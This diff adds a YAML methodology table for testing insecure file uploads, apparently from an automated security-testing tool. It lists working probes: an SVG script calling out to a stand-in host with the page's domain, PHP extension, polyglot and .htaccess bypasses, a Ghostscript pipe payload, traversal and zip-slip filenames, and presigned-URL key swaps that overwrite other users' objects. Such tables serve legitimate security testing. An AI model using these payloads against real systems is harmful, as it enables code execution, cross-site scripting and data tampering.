@@ -1,0 +1,142 @@
+# Upload serving-path channel table: where the stored bytes come back out, and
+# what "executed" can even mean there. Used by the insecure_file_uploads recipe
+# `channel` stage, before any extension payload is chosen.
+table: uploads/parse_paths
+class: insecure_file_uploads
+kind: channel
+checked: "2026-11-27"
+note: >-
+  The false negative this table prevents: uploading shell.php, getting a 200 and
+  a stored URL, then filing nothing because a GET returned the file with
+  Content-Type: application/octet-stream. Stored is not served, served is not
+  parsed, and parsed is not executed - each is a different oracle on a different
+  response. Decide the channel first, then pick the payload that channel can
+  execute. The .user.ini delay and the presigned-header tests are the two rows
+  that most often produce a wrong negative.
+source: "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html; https://docs.aws.amazon.com/AmazonS3/latest/userguide/using-presigned-url.html; https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file (all read 2026-11-27)"
+rows:
+  - id: stored-not-served
+    when: "channel.served == false"
+    do: 'POST the multipart upload, then GET the returned URL twice: once as uploaded, once with a .php suffix appended, and once with Range: bytes=0-64'
+    oracle: 'the stored URL returns 404/403 on both fetches, or returns the bytes with Content-Disposition: attachment and no interpreter output; the object is stored but reachable only through the app download route'
+    control: 'the same upload into a route that the app serves inline returns 200 with the bytes, proving the upload itself succeeded and the difference is the serving path'
+    proves: 'the file is a storage problem, not an execution problem; chaining stops here unless the download route itself is traversable'
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html (read 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: served-inline-same-origin
+    when: "channel.served == true and channel.origin == 'same'"
+    do: 'upload an SVG: <svg xmlns="http://www.w3.org/2000/svg" onload="fetch(''//oast.example/''+document.domain)"></svg>, then GET the stored URL in a browser context'
+    oracle: 'an OAST hit whose reported document.domain equals the application host, so script ran in the app origin'
+    control: 'a plain HTML page on the same host with the same fetch produces the hit, proving the listener and the browser path work'
+    proves: 'stored XSS on the app origin; nosniff alone does not stop image/svg+xml script on top-level navigation - Content-Disposition: attachment is the load-bearing directive'
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html (read 2026-11-27); RFC 6266 s4.2"
+    checked: "2026-11-27"
+
+  - id: served-inline-bucket-origin
+    when: "channel.served == true and channel.origin == 'bucket'"
+    do: 'same SVG upload, but read document.domain and location.host from inside the hit: fetch(''//oast.example/''+document.domain+''/''+location.host)'
+    oracle: 'the hit carries the bucket hostname, not the application host, so the script ran on a different origin'
+    control: 'the same SVG on the app origin reports the app domain, proving the payload itself is capable and the difference is the serving origin'
+    proves: 'the XSS is real but sits on the storage origin; impact depends on whether that origin holds cookies, is in the app CSP allowlist, or is a trusted CORS origin'
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html (read 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: executed-by-extension
+    when: "channel.interpreter == true"
+    do: 'upload a file named shell.php whose body is <?php echo 7*7;?> (and the sibling probe shell.phtml, shell.pHp, shell.php5), then GET the stored path'
+    oracle: 'the response body contains 49 rather than the source text, so the extension mapped to an interpreter'
+    control: 'the same body uploaded as shell.txt returns the literal <?php echo 7*7;?>, proving the upload is readable and the 49 came from execution'
+    proves: 'server-side code execution; the control also proves the interpreter is live before case or alternate-extension variants are blamed'
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html (read 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: executed-via-config-handler
+    when: "channel.interpreter == true and channel.htaccess_allowed == true"
+    do: 'upload .htaccess containing "AddType application/x-httpd-php .lol", then upload x.lol with the echo body and GET it; separately upload .user.ini containing auto_prepend_file=x.jpg'
+    oracle: 'x.lol returns 49 after the .htaccess lands; the .user.ini path prepends the jpg to every PHP response in the directory only after user_ini.cache_ttl (default 300 s) expires'
+    control: 'x.lol returns 404 or its source before the .htaccess upload, proving the handler mapping changed rather than the file being inherently executable'
+    proves: 'per-directory config re-maps handlers; .user.ini is read only by CGI/FastCGI SAPIs and only after the 300 s cache - do not report a negative inside that window (VERIFIED, PHP manual)'
+    source: "https://www.php.net/manual/en/configuration.file-per-user.php (read 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: parsed-by-converter
+    when: "channel.converter == true"
+    do: 'upload an SVG containing <image href="http://oast.example/x"/> and a PS/EPS containing %pipe%id; also send a 1x1 PNG as the benign twin'
+    oracle: 'an OAST hit from the converter host, or an error string naming a delegate such as "attempt to perform an operation not allowed by the security policy"'
+    control: 'the plain PNG upload converts without error, proving the conversion pipeline runs and the difference is the crafted document'
+    proves: 'the file reached a parser (ImageMagick, Ghostscript, ExifTool, PDF rasteriser); impact is a parser exploit, SSRF or file read, not code execution'
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html (read 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: content-type-follows-part-header
+    when: "channel.served == true"
+    do: 'upload the same PNG bytes twice in one session, first with multipart part header Content-Type: image/png and then with Content-Type: text/html; compare the download response Content-Type for each'
+    oracle: 'the download Content-Type changes with the declared part type, so the server stored the client claim instead of sniffing the bytes'
+    control: 'a second endpoint that sniffs bytes returns image/png for both parts, proving the two requests differ only in the declared type'
+    proves: 'type confusion is available: text/html on stored bytes turns any download into HTML if the response is served inline'
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html (read 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: magic-byte-polyglot
+    when: "channel.interpreter == true"
+    do: 'upload a file named x.gif containing GIF89a;<?php echo 7*7;?>, then the same bytes named x.gif.php, and read both back'
+    oracle: 'x.gif.php returns 49; x.gif returns the raw GIF bytes, and if a re-encode happened the PHP trailer is gone'
+    control: 'a pure <?php echo 7*7;?> named shell.php returns 49, proving the handler is live before the polyglot is credited'
+    proves: 'which check runs first: an extension allowlist that trusts the magic bytes is bypassed by the polyglot, while decode-and-re-encode strips it'
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html (read 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: windows-suffix-strip
+    when: "channel.os == 'windows'"
+    do: 'upload four names with the echo body: shell.php. (trailing dot), shell.php%20 (trailing space), shell.php::$DATA, shell.asp:.jpg; GET each stored path'
+    oracle: 'the stored file executes as PHP after Win32 strips the trailing dot or space, and ::$DATA writes the base name so the alternate data stream suffix is discarded'
+    control: 'shell.php stored and executed in the same directory proves the mapping, so the trailing-dot execution is the bypass and not a pre-existing handler'
+    proves: 'filename normalization happens after the extension check on Windows; trailing-dot/space and ADS suffixes are the same bypass family'
+    source: "https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file (read 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: filename-traversal-write
+    when: "channel.multipart == true"
+    do: 'multipart part with filename="../../../../var/www/html/x.php" and the echo body; then GET both /uploads/x.php and /x.php at the web root'
+    oracle: 'the file is readable at the escaped path outside the upload directory (or the app returns it from the web root), proving the writer honoured the name field'
+    control: 'filename="x.php" writes inside the upload dir and is readable there, proving the writer uses the name field at all'
+    proves: 'path traversal in the stored name (CWE-22 into CWE-434); basename() before the join is the kill'
+    source: "https://cwe.mitre.org/data/definitions/22.html (read 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: presigned-put-unsigned-header
+    when: "channel.signed_url == true"
+    do: 'take the presigned PUT URL unchanged and replay it with Content-Type: text/html added; then with Content-Disposition: inline; then with both'
+    oracle: '200 and the object is stored with text/html, so the header was outside X-Amz-SignedHeaders and the object now renders as HTML'
+    control: 'a presigned URL whose X-Amz-SignedHeaders includes content-type returns 403 SignatureDoesNotMatch when the header is changed, proving the signature check itself works'
+    proves: 'the upload client can set serving metadata the signer never authorised; the same test shape applies to GCS X-Goog-SignedHeaders'
+    source: "https://docs.aws.amazon.com/AmazonS3/latest/userguide/using-presigned-url.html (read 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: presigned-put-key-swap
+    when: "channel.signed_url == true"
+    do: 'rewrite the object key inside the signed URL path from users/<self>/avatar.png to users/<victim>/avatar.png and PUT the same bytes'
+    oracle: '403 SignatureDoesNotMatch, because the key is part of the canonical request. A 200 means the key was not bound and the object was overwritten'
+    control: 'the unmodified URL PUTs 200 and the object exists under the intended prefix, proving the method, body and expiry are valid'
+    proves: 'key binding in the signature; a 200 here is arbitrary-object overwrite, which is the finding, not a failed test'
+    source: "https://docs.aws.amazon.com/AmazonS3/latest/userguide/using-presigned-url.html (read 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: presigned-get-response-override
+    when: "channel.signed_url == true"
+    do: 'append &response-content-type=text/html&response-content-disposition=inline to a presigned GET for an uploaded object, then open it in a browser'
+    oracle: 'the object renders as HTML under the bucket origin, so an unsigned response-override parameter changed the served type'
+    control: 'the URL without the override returns the stored Content-Type, proving the object exists and only the override changed the rendering'
+    proves: 'stored XSS on the bucket origin via response-content-type; the brief marks the unsigned-parameter acceptance as probe-per-URL, so do not generalise it'
+    source: "https://docs.aws.amazon.com/AmazonS3/latest/API/API_GetObject.html (read 2026-11-27)"
+    checked: "2026-11-27"
+
+  - id: archive-member-traversal
+    when: "channel.archive_extract == true"
+    do: 'upload a zip (and a tar.gz) whose member is ../../../../tmp/metis-zip-slip.txt containing a marker, then read /tmp/metis-zip-slip.txt through any file-read or download path'
+    oracle: 'the marker is readable outside the extraction directory'
+    control: 'a member ok.txt inside the destination is readable after extraction, proving the extraction ran and the writer works'
+    proves: 'zip-slip (CWE-22) on the archive path; canonicalising each member against the destination root is the kill'
+    source: "https://cwe.mitre.org/data/definitions/22.html (read 2026-11-27)"
+    checked: "2026-11-27"
